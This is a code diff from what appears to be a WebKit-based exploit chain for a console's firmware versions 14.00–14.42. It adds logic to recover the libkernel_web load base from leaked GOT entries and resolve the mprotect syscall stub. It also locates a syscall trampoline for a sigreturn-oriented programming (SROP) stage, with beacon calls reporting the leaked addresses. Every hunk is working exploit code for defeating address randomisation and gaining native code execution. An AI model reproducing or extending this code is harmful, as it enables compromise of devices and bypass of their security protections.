@@ -312,6 +312,15 @@ const GOT_SCAN_SLOTS = 8192;
 const TEXT_END = 0x6ae0000;
 const IMAGE_END = 0x8000000;
 
+// GOT slot (relative to GOT_OFFSET) importing libkernel_web mprotect.
+const mpSlotForFw = (fw) => (fw === '14.00' || fw === '14.10') ? 0x33b8 : (fw === '14.40' || fw === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8;
+// Fixed libkernel_web RVAs (identical across 14.00-14.42). mprotect is the
+// syscall stub `mov rax, 74; mov r10, rcx; syscall; ret`, so +7 is the
+// generic syscall trampoline used by the SROP stage.
+const LK_ERRNO_RVA = 0xf890;
+const LK_MPROTECT_RVA = 0x1cb80;
+const LK_IMAGE_SPAN = 0xc0000;
+
 function read_got_values(module) {
   const values = new Array(GOT_SCAN_SLOTS).fill(0);
   // Only three GOT pages are needed: longjmp @0x2828 (page 0x2000),
@@ -440,21 +449,49 @@ function resolve_kernel(module) {
     if (off >= 0x3000 && off < 0x4000) return read_qword(gotPage3, off - 0x3000);
     return 0;
   };
-  const allExternal = [];
+  // Collect every GOT value that looks like a shared-library pointer. Do NOT
+  // filter by a numeric "WebKit image" span here: libkernel_web (and other
+  // libraries) can be mapped inside that span by ASLR, which used to drop all
+  // libkernel imports and fail later with NO_MPROTECT_ENTRY.
+  const allLib = [];
   const collectPage = (page, base) => {
     for (let i = 0; i < 512; i++) {
       const value = read_qword(page, i * 8);
-      // Exclude only the actual WebKit image, not the whole 128MB span: another
-      // library (libkernel) can be mapped numerically inside that span.
-      if (in_lib(value) && !(value >= module + 0x4000000 && value < module + 0x7380000)) {
-        allExternal.push({ slot: base + i * 8, value });
-      }
+      if (in_lib(value)) allLib.push({ slot: base + i * 8, value });
     }
   };
   collectPage(gotPage0, 0x0000);
   collectPage(gotPage2, 0x2000);
   collectPage(gotPage3, 0x3000);
-  allExternal.sort((a, b) => a.value - b.value);
+  allLib.sort((a, b) => a.value - b.value);
+
+  // Exact libkernel_web base recovery from fixed GOT slots: errno (slot 0x2950)
+  // and mprotect (mpSlot) are relocations against libkernel_web exports at
+  // fixed RVAs, so (got value - RVA) is the libkernel_web load base. Pick the
+  // anchor whose derived base contains the most GOT imports.
+  const mpSlot = mpSlotForFw(GOT_FW);
+  const mpRaw = read_qword(gotPage3, mpSlot - 0x3000);
+  const pageAligned = (value) => value > 0 && value % 0x1000 === 0;
+  const errnoBase = in_lib(errno_ptr) && pageAligned(errno_ptr - LK_ERRNO_RVA) ? errno_ptr - LK_ERRNO_RVA : 0;
+  const mpBase = in_lib(mpRaw) && pageAligned(mpRaw - LK_MPROTECT_RVA) ? mpRaw - LK_MPROTECT_RVA : 0;
+  let lkBase = 0;
+  let lkFromBase = [];
+  for (const candidate of [errnoBase, mpBase]) {
+    if (!candidate) continue;
+    const entries = allLib.filter((e) => e.value >= candidate && e.value < candidate + LK_IMAGE_SPAN);
+    if (entries.length > lkFromBase.length || (entries.length === lkFromBase.length && candidate === errnoBase && errnoBase === mpBase)) {
+      lkBase = candidate;
+      lkFromBase = entries;
+    }
+  }
+  if (lkFromBase.length < 8) {
+    lkBase = 0;
+    lkFromBase = [];
+  }
+
+  // Legacy value-gap clustering, kept as a fallback for firmware without
+  // measured libkernel_web RVAs.
+  const allExternal = allLib.filter((e) => !(e.value >= module + 0x4000000 && e.value < module + 0x7380000));
   const clusterAround = (slotOffset) => {
     const idx = allExternal.findIndex((e) => e.slot === slotOffset);
     if (idx < 0) return [];
@@ -466,12 +503,23 @@ function resolve_kernel(module) {
   };
   const cluster14 = clusterAround(14 * 8);
   const clusterErrno = clusterAround(0x2950);
-  const lkEntries = clusterErrno.length ? clusterErrno : cluster14;
+  const lkEntries = lkFromBase.length ? lkFromBase : clusterErrno.length ? clusterErrno : cluster14;
   const lk_entry = lkEntries.length ? lkEntries[0].value : 0;
+
+  // Resolve mprotect independently of cluster membership. If its GOT slot is
+  // still an unresolved PLT stub on 14.40/14.42 (measured RVAs only), fall
+  // back to libkernel_web base + the fixed mprotect syscall-stub RVA.
+  let mpEntry = null;
+  if (in_lib(mpRaw) && (!lkBase || (mpRaw >= lkBase && mpRaw < lkBase + LK_IMAGE_SPAN))) {
+    mpEntry = { slot: mpSlot, value: mpRaw };
+  } else if (lkBase && (GOT_FW === '14.40' || GOT_FW === '14.42')) {
+    mpEntry = { slot: mpSlot, value: lkBase + LK_MPROTECT_RVA };
+  }
+
   const lj_delta = longjmp_fn - setjmp_fn;
   beacon(
     'LK-TARGETED',
-    `errno=0x${hex64(errno_ptr)}|str=0x${hex64(strerror_ptr)}|c14=${cluster14.length}|cE=${clusterErrno.length}|n=${lkEntries.length}|first=0x${hex64(lk_entry)}|last=0x${hex64(lkEntries.length ? lkEntries[lkEntries.length - 1].value : 0)}|setjmp=0x${hex64(setjmp_fn)}|longjmp=0x${hex64(longjmp_fn)}|delta=0x${hex64(lj_delta)}`,
+    `errno=0x${hex64(errno_ptr)}|str=0x${hex64(strerror_ptr)}|c14=${cluster14.length}|cE=${clusterErrno.length}|n=${lkEntries.length}|base=0x${hex64(lkBase)}|fromBase=${lkFromBase.length}|mpRaw=0x${hex64(mpRaw)}|mpBase=0x${hex64(mpBase)}|first=0x${hex64(lk_entry)}|last=0x${hex64(lkEntries.length ? lkEntries[lkEntries.length - 1].value : 0)}|setjmp=0x${hex64(setjmp_fn)}|longjmp=0x${hex64(longjmp_fn)}|delta=0x${hex64(lj_delta)}`,
   );
   beacon(
     'GOT-SLOTS',
@@ -489,6 +537,9 @@ function resolve_kernel(module) {
     // Lowest libkernel text pointer in the import cluster:
     syscall_wrapper: lk_entry + 7,
     lkEntries,
+    mpEntry,
+    mpRaw,
+    lkBase,
     // No trusted 14.20 errno/notify symbols yet; userland helpers must not call these until measured.
     errno_fn: 0,
     notify_fn: 0,
@@ -785,9 +836,10 @@ async function boot_native_stage(handoff) {
     // the setjmp/longjmp slots) is present in every run with a KASLR-stable
     // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
     // 7-byte mov rax,imm32 prefix, per the verified lk_umtx_op stub note).
-    const mpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
-    const mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
-    if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY');
+    const mpSlot = mpSlotForFw(GOT_FW);
+    let mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
+    if (!mpEntry) mpEntry = targets.mpEntry;
+    if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY|b=0x' + hex64(targets.lkBase) + '|raw=0x' + hex64(targets.mpRaw) + '|n=' + targets.lkEntries.length);
 
     // Direct SROP via the generic syscall trampoline: invoke syscall 417
     // (sigreturn) with RDI pointing at a fake ucontext in the stage. If the
